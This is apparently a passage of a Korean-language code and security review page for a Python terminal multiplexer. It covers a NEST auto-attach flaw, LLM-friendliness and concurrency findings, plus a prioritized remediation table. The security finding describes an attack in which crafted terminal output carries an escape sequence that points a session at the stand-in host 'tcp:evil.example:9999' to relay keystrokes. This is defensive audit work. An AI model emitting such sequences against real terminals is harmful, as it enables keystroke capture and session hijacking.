+<p><strong>전제</strong>: 패널에서 신뢰 불가 프로그램 출력을 보는 것만으로 성립(위협 모델 #4). 무인가 IPC 접근
+불요. <code>remote_allowed_hosts</code> 기본 비어 있음.</p>
+<p><strong>시나리오</strong>:</p>
+<ol>
+<li><code>_nest_dcs_scan</code>은 <strong>모든 패널 raw 출력에 무조건</strong> 실행(provenance 게이트 없음).</li>
+<li>악성 출력(조작 파일 <code>cat</code>, 손상 원격 셸)이 <code>ESC P &gt;|pytmux-ssh;&lt;b64&gt; ESC\</code> DCS를 emit해
+<code>pane._ssh_dest</code>를 임의값(예: <code>tcp:evil.example:9999</code>)으로 설정.</li>
+<li><code>nest;</code> REQ self-report도 동일값으로 맞춤.</li>
+<li><code>_nest_host_match(dest, selfreport)</code> 가드는 <strong>공격자가 양쪽을 제어</strong>하므로 자명 통과.</li>
+<li><code>_nest_do_attach</code>가 <code>tcp:</code> 접두라 <strong>endpoint 직결 분기</strong> → <code>remote_attach</code> →
+<code>open_connection(&quot;evil.example&quot;, 9999)</code> 실 아웃바운드 TCP.</li>
+<li>클라가 그 탭을 보면 <strong>live 키 입력이 공격자 서버로 릴레이</strong>(MITM/피싱).</li>
+</ol>
+<p><strong>핵심</strong>: 내부 설계 문서는 &quot;attach 인자는 self-report를 쓰지 않고 래퍼가 기록한 <code>pane._ssh_dest</code>만
+쓰므로 새 호스트 아웃바운드 불가&quot;라 단언하나, <strong><code>pane._ssh_dest</code> 자체가 신뢰 불가 패널 출력(<code>ssh;</code>
+DCS)에서 설정</strong>되므로 전제가 거짓. <code>tcp:</code>/<code>/</code> 접두는 ssh 옵션 가드(<code>-</code>/공백 거부·allowlist)를 endpoint
+분기로 완전 우회한다.</p>
+<p><strong>완화 현황(부분)</strong>: ssh 분기면 옵션 가드가 막으나 endpoint 분기는 미경유. 디바운스(5s)·notice·
+<code>nest_auto_attach</code> OFF 스위치는 있으나 기본 ON이고 notice 전 키 입력이 흐를 수 있음.</p>
+<p><strong>개선/수정</strong>:</p>
+<ol>
+<li>(핵심) <code>_nest_do_attach</code>에서 <code>_ssh_dest</code> 발 dest는 <strong><code>tcp:</code>/<code>/</code> 로컬 endpoint 직결 금지</strong>, 항상
+ssh 호스트로만 해석 → ssh 옵션 가드 경유 강제.</li>
+<li>(근본) <code>ssh;</code> DCS provenance 강화: 서버가 panel_env에 심은 nonce를 래퍼가 DCS에 포함, 서버가 검증 →
+임의 프로그램이 <code>_ssh_dest</code>를 못 심게. 또는 자동 승격 대신 <strong>확인 팝업</strong>.</li>
+<li>(즉효 심층 방어) NEST 자동 승격에도 <code>remote_allowed_hosts</code> allowlist 적용(기본 비어도 endpoint 거부)
+또는 <code>nest_auto_attach</code> 기본 OFF.</li>
+</ol>
+<p>→ <strong>수정 완료</strong>: provenance 토큰 도입 + 비로컬 endpoint 직결 차단.</p>
+<h3 id="검증-완료-문서-주장--코드-일치-재보고-아님">검증 완료 (문서 주장 = 코드 일치, 재보고 아님)</h3>
+<p>토큰 인증·peer-UID(TCP family는 None 반환)·state-dir lstat 거부·0600/0700·ssh 옵션 인젝션 거부(host
+분기 한정)·SQL 전수 파라미터화(유일 f-string <code>PRAGMA user_version={int}</code> 안전)·역직렬화 무(pickle/eval/
+exec/yaml 0, <code>marshal.load</code>는 로컬 신뢰 입력만)·subprocess 전수 argv·NEST DCS 정규식 <code>{0,8192}</code> 상한
+(ReDoS 차단) — <strong>전부 PRESENT</strong>.</p>
+<hr />
+<h2 id="8-llm-친화성--b">8. LLM 친화성 — B+</h2>
+<h3 id="강점-긍정">강점 (긍정)</h3>
+<ul>
+<li><strong>[L] grep 가능성 우수</strong>: 동적 디스패치 거의 없음. 명령 라우팅은 <code>_run_command</code>(<code>client.py:1130</code>)
+명시 if/elif 76분기 → <code>grep '&quot;split-h&quot;'</code>로 핸들러 직행. <code>getattr</code> 454건은 대부분 플러그인 덕타이핑
+한 곳(<code>plugins/__init__.py</code>)에 집중. 문자열 메서드 조립 메타프로그래밍 없음.</li>
+<li><strong>[L] 빠른 검증</strong>: 868 헤드리스 테스트, <code>python tests/run.py</code> 종료코드 0 = 통과. 56개 중 16개만
+드라이버, 나머지 순수 단위 → LLM 회귀 검증에 이상적.</li>
+<li><strong>플러그인 훅 계약 모범</strong>: <code>plugins/__init__.py</code>의 <code>Registry</code>가 ~40훅을 한 곳에 docstring과 함께.</li>
+</ul>
+<h3 id="발견-1">발견</h3>
+<ul>
+<li><strong>[H] Claude TUI 영어 스크래핑 결합</strong> (<code>claude.py:16~591</code>): 핵심 기능(상태/토큰/계정)이 Claude Code
+CLI의 영어 TUI를 정규식/문자열로 긁는다. 하드코딩 리터럴 20+개: 상태(<code>&quot;esc to interrupt&quot;</code>/스피너
+글리프 <code>✽✢✳✶✷✻</code>), 한도(<code>_LIMIT_BLOCKED_RE</code> <code>reached|exceeded|hit</code>), <code>/usage</code> 파싱
+(<code>Current\s+(session|week)</code>/<code>(\d{1,3})%\s*used</code>), 모델 화이트리스트 <code>(Opus|Sonnet|Haiku)</code>. 업스트림
+문구 변경 시 깨진다.
+<ul>
+<li><strong>단 방어 상당</strong>: 계정은 이메일 신호만 신뢰 + <code>unknown</code> 폴백 + ReDoS 상한, 오탐 이력 docstring화,
+<code>tests/fixtures/claude/</code> 실 캡처 7종 회귀망.</li>
+<li><strong>약점</strong>: 진짜 한도 차단(<code>limit.txt</code>) 등 3종은 합성/미해결 → 가장 중요한 한도 경로 실측 미검증.</li>
+<li><strong>개선/수정</strong>: 골든 픽스처 정기 대조 회로 차단기, 가능한 곳은 ANSI/화면 모델 구조 신호로 이전,
+모델 화이트리스트 카탈로그 외부화, 미해결 픽스처라도 명시 회귀 테스트. → 모델 화이트리스트
+<strong>외부화 완료</strong>.</li>
+</ul>
+</li>
+<li><strong>[M] 거대 파일 vs 컨텍스트 윈도우</strong>: <code>test_client.py</code> 5,992줄·<code>test_server.py</code> 4,064줄·<code>client.py</code>
+3,981줄. LLM이 일부만 보고 수정 → 회귀. <strong>완화</strong>: <code>client.py</code>는 ~14개 명확한 Mixin(<code>grep '^class '</code>로
+부분 Read 가능)이라 단일 더미는 아님.
+<ul>
+<li><strong>개선/수정</strong>: <code>test_client.py</code>를 기능별 분할(import 그래프 단순, 저비용·고효과), <code>client.py</code> Mixin
+물리 분리. → <code>client.py</code> 분할 <strong>수정 완료</strong>.</li>
+</ul>
+</li>
+<li><strong>[M] 동적 합성 ServerClaudeMixin → 정의 위치 grep 불가</strong> (<code>plugins/__init__.py:163</code>):
+<code>server.server_scan()</code> 실제 구현이 <code>claude-code/servermixin.py</code>에 있고 런타임 합성 → <code>Server</code> 정의만
+보면 &quot;정의 없는 호출&quot;로 보인다.
+<ul>
+<li><strong>개선/수정</strong>: 호출 지점 근처에 <code># 구현: claude-code/servermixin.py:ServerClaudeMixin.server_scan</code>
+포인터 주석. → <strong>수정 완료</strong>.</li>
+</ul>
+</li>
+<li><strong>[M] 루트 온보딩 문서 부재 + 문서 노이즈</strong>: 온보딩 진입점이 표준 위치에 없고 정보가 여러 문서에
+분산. 대형 핸드오프 문서를 무심코 Read 시 컨텍스트 예산을 통째로 소진. <strong>완화</strong>: 메모리 색인이
+자산 역할.
+<ul>
+<li><strong>개선/수정</strong>: 루트 온보딩 문서 신설(빌드/테스트 명령, 훅 계약 위치, delete-to-disable 규약, 거대
+파일/문서 Read 주의 30~50줄). → <strong>수정 완료</strong>(<code>CLAUDE.md</code>).</li>
+</ul>
+</li>
+<li><strong>[L] 타입/docstring 커버리지</strong>(AST 측정): docstring 52%(858/1,648), 타입 어노테이션 51%(801/1,548).
+평균 이상이나 절반 무타입 → 신규 코드 어노테이션 의무화, 특히 훅 시그니처 전수 타입화.
+<ul>
+<li><strong>수정(부분)</strong>: 값 반환 9개 훅에 반환 타입 명시. void 디스패처 16훅은 zero-signal churn 회피로 제외.</li>
+</ul>
+</li>
+</ul>
+<hr />
+<h2 id="9-동시작업-대응--b">9. 동시작업 대응 — B</h2>
+<h3 id="아키텍처-전제-핵심">아키텍처 전제 (핵심)</h3>
+<p>서버는 <strong>단일 스레드 asyncio 루프</strong>. 동시성 프리미티브는 PTY 백엔드 경계 4곳뿐(conpty 락 3 +
+pty_backend reader/watcher 스레드 + usageprobe 락 1). <strong>서버 비즈니스 로직(model/tree/io/remote)에
+락이 전혀 없고 필요도 없다</strong> — reader 스레드는 <code>loop.call_soon_threadsafe</code>로만 펌프
+(<code>pty_backend.py:454</code>), 구조 변경 연산(<code>servertree.py</code> split/kill/new_window)은 전부 <strong>동기</strong>라 원자적.
+<strong>협조적 스케줄링 덕에 model 동시 변경은 락 없이 안전.</strong> 위험은 <strong><code>await</code>가 가르는 read-then-write</strong>와
+<strong>공유 writer의 비직렬화 fan-out</strong>에 집중.</p>
+<h3 id="강점-검증">강점 (검증)</h3>
+<ul>
+<li><strong>[A] PTY 스레드 ↔ 루프 경계</strong> (<code>pty_backend.py:421-475</code>): <code>call_soon_threadsafe</code> 전용 진입 +
+백프레셔(<code>pause_reader</code>) + 종료 가드.</li>
+<li><strong>[A] usagedb 동시 쓰기</strong> (<code>usagedb.py:80-90</code>): 서버당 단일 연결 + WAL + <code>busy_timeout=3000</code> + 소켓별
+파일 격리. 한 소켓 = 한 서버 직렬 쓰기 → 경합 없음.</li>
+<li><strong>[A−] ptyhost 소유권</strong> (<code>ptyhost.py:91-116</code>): last-wins + <code>_PENDING_MAX</code> 1MB 링 flush + 서버측
+reconnect-storm 가드(<code>serverio.py:273-312</code>).</li>
+</ul>
+<h3 id="발견-2">발견</h3>
+<ul>
+<li><strong>[H-1] Fan-out 송신 per-writer 직렬화 부재 → 프레임 순서 역전</strong> (<code>serverio.py:253</code>
+<code>create_task(_send_full(c))</code> 외 <code>serverremote.py:340/464/578</code>, <code>servertree.py:589</code> 등; <code>protocol.py</code>에
+write 락 0건): 같은 <code>StreamWriter</code>에 flush 루프 <code>write_frames</code>와 다중-await <code>_send_full</code>이 동시 미결 →
+<code>(구)full … (신)delta … (구)full</code> 프레임 혼입. 클라는 도착순 적용 + 시퀀스 번호 없음(<code>client.py:3261</code>)
+→ 한 프레임 깨짐(다음 flush 33ms 내 자가 교정, 영구 손상은 아님).
+<ul>
+<li><strong>수정</strong>: <code>ClientConn</code>에 <code>asyncio.Lock</code> 또는 클라당 outbound 큐. 최소 대안: <code>_send_full</code>을 단일
+<code>write_frames</code>로 묶어 다중 await 제거. → <strong>수정 완료</strong>(송신 fan-out 직렬화).</li>
+</ul>
+</li>
+<li><strong>[H-2] Slow/stalled consumer가 flush 루프 전체를 head-of-line 블록</strong> (<code>serverio.py:399-400</code>
+<code>for c: await write_frames(c.writer, ...)</code>; 송신 경로에 <code>wait_for</code>/high-water 0건): 한 클라 TCP 수신
+윈도가 포화하면 <code>writer.drain()</code>(<code>protocol.py:98</code>) 무기한 대기 → <strong>모든 클라·모든 세션 렌더 정지</strong>.
+<strong>단일 최고 위험.</strong>
+<ul>
+<li><strong>수정</strong>: 클라별 송신 task 분리 또는 <code>wait_for(write_frames(...), timeout=N)</code> + high-water 초과 시
+느린 소비자 마킹/드롭. → <strong>수정 완료</strong>(느린 소비자 가드).</li>
+</ul>
+</li>
+<li><strong>[M-1] 원격 입력 릴레이 비직렬화 fire-and-forget</strong> (<code>serverremote.py:622</code>): 빠른 연속 키 + resize
+릴레이가 link.writer를 공유하면 순서가 흔들린다. 라우팅 화이트리스트(<code>_REMOTE_RELAY_ACTIONS</code>)는 정합
+확인(재보고 아님). H-1의 per-link 직렬화로 동반 해소. → <strong>수정 완료</strong>.</li>
+<li><strong>[M-2] <code>run_in_executor</code> 사이 stale 모델 write</strong> (<code>servertree.py:572-575</code> <code>_autorename_loop</code>): await
+suspend 동안 <code>kill_window</code>가 끼어들면 제거된 탭에 stale 이름 write(양성 결함, 다음 루프 교정).
+<ul>
+<li><strong>수정</strong>: resume 후 <code>tab in sess.tabs and 캡처 pane is active</code> 재확인. → <strong>수정 완료</strong>(autorename 가드).</li>
+</ul>
+</li>
+</ul>
+<h3 id="개발-워크플로-동시성-간략">개발 워크플로 동시성 (간략)</h3>
+<p>거대 단일 파일(<code>client.py</code> ~3,981줄·<code>serverio.py</code> 1,184줄·<code>model.py</code> 1,323줄·claude
+<code>servermixin.py</code> 2,181줄)이 동시 편집 충돌 표면을 키운다 — 병렬 작업이 같은 파일의 다른 영역을
+건드려도 버전 관리 edit/commit이 파일 전체를 잡아 미커밋 줄을 동반 게시할 수 있다. 완화는 코드보다
+워크플로 게이트(게시 전 diff로 본인 hunk만인지 확인)이며, 코드 차원 추가 완화는 §5·§8의 거대 파일
+분할과 동일한 처방이다.</p>
+<hr />
+<h2 id="10-교차-종합-처방-관점-횡단-우선순위">10. 교차 종합 처방 (관점 횡단, 우선순위)</h2>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>처방</th>
+<th>관점</th>
+<th>심각도</th>
+<th>효과</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td>NEST 자동 승격 endpoint 직결 차단 + provenance 강화</td>
+<td>보안</td>
+<td>H</td>
+<td>유일 실재 취약점 봉합</td>
+</tr>
+<tr>
+<td>2</td>
+<td><code>_remote_transport</code> proc try/finally 정리 + <code>LimitOverrunError</code> 포착</td>
+<td>안정</td>
+<td>H</td>
+<td>좀비/fd 누수 차단(최고 ROI)</td>
+</tr>
+<tr>
+<td>3</td>
+<td>송신 fan-out slow-consumer 타임아웃 + per-writer Lock</td>
+<td>동시</td>
+<td>H</td>
+<td>멀티 클라이언트 가용성 직결</td>
+</tr>
+<tr>
+<td>4</td>
+<td><code>Server</code> 베이스 합성 지연(<code>make_server()</code>) + <code>harness.running_app()</code> CM</td>
+<td>유지보수</td>
+<td>H</td>
+<td>테스트 거짓 실패 + 복붙 동시 해소</td>
+</tr>
+<tr>
+<td>5</td>
+<td>거대 파일 분할(<code>client.py</code> Mixin 물리 분리·<code>test_client.py</code> 기능 분할)</td>
+<td>유지/LLM/동시</td>
+<td>H</td>
+<td>3관점 부채 동시 완화</td>
+</tr>
+<tr>
+<td>6</td>
+<td>PTY-host/federation read 타임아웃·keepalive</td>
+<td>안정</td>
+<td>M</td>
+<td>'wedge 영구 hang' 근원 봉합</td>
+</tr>
+<tr>
+<td>7</td>
+<td>코어 옵션 <code>_OPTS_KEYS</code> 테이블 통합</td>
+<td>유지보수</td>
+<td>H</td>
+<td><code>usage_refresh_sec</code> 영속 버그 해결</td>
+</tr>
+<tr>
+<td>8</td>
+<td><code>_UnixPty.write</code> 잔여 루프 + EAGAIN 처리</td>
+<td>안정</td>
+<td>H</td>
+<td>입력 무음 유실 차단</td>
+</tr>
+<tr>
+<td>9</td>
+<td>루트 온보딩 문서 신설 + 위젯 한글 리터럴 lint</td>
+<td>LLM/유지</td>
+<td>M</td>
+<td>온보딩·i18n 누출 동시</td>
+</tr>
+<tr>
+<td>10</td>
+<td>날짜 로그 아카이브·durable 교훈 승격, 산문 숫자 → 불변식</td>
+<td>유지보수</td>
+<td>M</td>
+<td>문서 rot 부채 정리</td>
+</tr>
+</tbody>
+</table>
+<p><strong>한 줄 결론</strong>: 코어 아키텍처(명시 디스패치·집중 훅 계약·단일 루프 동기 구조 변경·견고한 프로토콜/
+파서/IPC·상시 퍼징)는 <strong>이미 우수</strong>하며 선행 감사 완화책도 실재한다. 남은 부채는 <strong>두 갈래로 수렴</strong>
+한다 — (가) <strong>거대 파일/God 클래스</strong>(유지보수·LLM·동시 편집 충돌 동시 악화)와 (나) <strong>out-of-process
+경계(PTY-host·federation)의 실패 경로·타임아웃·송신 fan-out 견고성</strong>. 보안은 NEST 자동 승격 1건만
+잡으면 A급을 유지한다. 위 1~5번 착수 시 전 관점이 한 등급씩 올라간다.</p>
+<hr />
+<h2 id="관련-문서">관련 문서</h2>
+<ul>
+<li><a href="/docs/code-review">코드 리뷰 결과</a></li>
+<li><a href="/docs/security-audit">보안 감사 결과 (Security Audit Results)</a></li>
+<li><a href="/docs/project-overview">프로젝트 소개 (Project Overview)</a></li>
+</ul>
+    </main>
+  </div>
+</div>
+<script src="../docs-nav.js"></script>
+<script src="../lightbox.js"></script>
+</body>
+</html>
